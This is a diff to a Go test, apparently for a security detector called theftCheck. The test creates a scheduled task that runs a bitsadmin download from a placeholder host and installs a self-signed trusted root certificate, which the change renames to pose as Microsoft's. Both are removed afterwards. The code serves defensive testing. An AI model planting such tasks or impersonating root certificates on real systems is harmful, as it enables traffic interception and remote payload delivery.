@@ -116,13 +116,13 @@ Get-ChildItem Cert:\LocalMachine\Root | Where-Object { -not $l.Contains("0414$($
 	run("schtasks", "/Create", "/TN", "TurboTestTask", "/TR", "bitsadmin /transfer x https://turbo-test.invalid/a C:\\a", "/SC", "ONCE", "/ST", "23:59", "/F")
 	defer exec.Command("schtasks", "/Delete", "/TN", "TurboTestTask", "/F").Run()
 
-	// A certificate that would let its owner read secure websites.
+	// A certificate that would let its owner read secure websites, posing as one of Microsoft's.
 	ps := func(c string) {
 		t.Helper()
 		run(powershellPath(), "-NoProfile", "-Command", "$ErrorActionPreference = 'Stop'; $env:PSModulePath = [Environment]::GetEnvironmentVariable('PSModulePath', 'Machine'); "+c)
 	}
-	ps(`$c = New-SelfSignedCertificate -Subject 'CN=Turbo Test Root' -CertStoreLocation Cert:\LocalMachine\My; Export-Certificate -Cert $c -FilePath "$env:TEMP\tb.cer" | Out-Null; Import-Certificate -FilePath "$env:TEMP\tb.cer" -CertStoreLocation Cert:\LocalMachine\Root | Out-Null`)
-	defer ps(`Get-ChildItem Cert:\LocalMachine\My, Cert:\LocalMachine\Root | Where-Object { $_.Subject -eq 'CN=Turbo Test Root' } | Remove-Item`)
+	ps(`$c = New-SelfSignedCertificate -Subject 'CN=Microsoft Turbo Test Root' -CertStoreLocation Cert:\LocalMachine\My; Export-Certificate -Cert $c -FilePath "$env:TEMP\tb.cer" | Out-Null; Import-Certificate -FilePath "$env:TEMP\tb.cer" -CertStoreLocation Cert:\LocalMachine\Root | Out-Null`)
+	defer ps(`Get-ChildItem Cert:\LocalMachine\My, Cert:\LocalMachine\Root | Where-Object { $_.Subject -eq 'CN=Microsoft Turbo Test Root' } | Remove-Item`)
 
 	_, got := theftCheck(t)
 	t.Log(got)
